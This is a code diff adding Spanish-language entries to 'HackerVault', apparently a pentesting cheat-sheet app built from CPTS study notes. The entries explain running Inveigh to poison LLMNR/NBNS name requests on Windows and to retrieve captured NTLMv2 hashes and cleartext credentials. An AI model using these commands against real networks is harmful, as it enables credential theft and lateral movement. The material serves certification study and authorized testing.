+   info:"Si <b>-SMB Y</b> sigue sin activarse estando ya elevado, el servicio nativo <b>Server</b> de Windows suele tener el puerto 445 ocupado. Detenerlo antes de lanzar Inveigh con <b>Stop-Service -Name \"Server\" -Force</b>, y al terminar restaurarlo con <b>Start-Service -Name \"Server\"</b> para no dejar el host en estado anomalo.", examples:["Start-Service -Name \"Server\""], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Etiquetas en la salida en vivo", short:"[NBNS type disabled] vs [response sent]", cmd:"# Leer la consola en vivo mientras Inveigh corre",
+   info:"<b>[NBNS type disabled]</b>: Inveigh vio la peticion pero no respondio porque ese sufijo NetBIOS esta deshabilitado por defecto (ej. &lt;1D&gt; Local Master Browser, &lt;1C&gt; Domain Controller). <b>[response sent]</b>: Inveigh si contesto haciendose pasar por ese nombre — este es el envenenamiento real. El sufijo <b>&lt;00&gt;</b> (Workstation Service) es el que normalmente esta habilitado y el relevante para capturar hashes.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Revisar lo capturado (background)", short:"Get-Inveigh / Watch-Inveigh / Stop-Inveigh", cmd:"Get-Inveigh -NTLMv2Unique",
+   info:"Al presionar una tecla la consola deja de mostrar la actividad en vivo, pero Inveigh sigue corriendo en background. <b>Get-Inveigh</b>: estado general. <b>Get-Inveigh -NTLMv2</b>: todos los hashes (con duplicados). <b>Get-Inveigh -NTLMv2Unique</b>: un hash unico por usuario. <b>Get-Inveigh -Cleartext</b>: credenciales en claro si las hubo. <b>Watch-Inveigh</b>: vuelve a la vista en vivo. <b>Stop-Inveigh</b>: detiene Inveigh por completo.", examples:["Get-Inveigh","Stop-Inveigh"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"InveighZero (Inveigh.exe, C#)", short:"version compilada, consola interactiva con ESC", cmd:".\\Inveigh.exe",
+   info:"Reescritura en C#, ya compilada (no requiere Import-Module). La tecla <b>ESC</b> entra/sale de una consola interactiva mientras sigue corriendo. Comandos equivalentes a los cmdlets de PowerShell: <b>GET NTLMV2UNIQUE</b> (= Get-Inveigh -NTLMv2Unique), <b>GET NTLMV2USERNAMES</b> (usuarios e IPs capturados), <b>GET CLEARTEXT</b> (credenciales en claro), <b>STOP</b> (= Stop-Inveigh).", examples:["GET NTLMV2UNIQUE","GET NTLMV2USERNAMES","GET CLEARTEXT","STOP"], source:"CPTS - Active Directory Enumeration & Attacks"}
+ ]}
+);
 
 /* ===== HELP_MAP + hydrateHelp (verbatim) ===== */
 const HELP_MAP = {
@@ -1080,6 +1197,7 @@ const HELP_MAP = {
   "SecLists":"# Wordlists (sin CLI): ls /usr/share/seclists · apt show seclists",
   "Encoders / Decoders":"base64 --help · xxd -h · man tr",
   "Kerbrute":"kerbrute -h · kerbrute userenum -h",
+  "Inveigh":"Get-Help Invoke-Inveigh -Full · Get-Help Invoke-Inveigh -Examples · (Get-Command Invoke-Inveigh).Parameters",
   "Attacking LSASS":"pypykatz -h · rundll32 (comsvcs MiniDump) · netexec smb -h",
   "Windows Credential Manager":"cmdkey /? · runas /?",
   "Pass-the-Hash (PtH)":"netexec smb -h · impacket-psexec -h · evil-winrm -h",
@@ -1094,7 +1212,7 @@ function hydrateHelp(){ (data||[]).forEach(t=>{ if(t && (t.help===undefined || t
    MOTOR DE LA APLICACION — HackerVault
    ============================================================ */
 const LS_DATA="hackervault_data_v1", LS_VARS="hackervault_vars_v1", LS_BVER="hackervault_basever";
-const BASE_VERSION=6;
+const BASE_VERSION=8;
 const BASE_DATA=JSON.parse(JSON.stringify(DATA));
 
 /* ---- persistencia ---- */
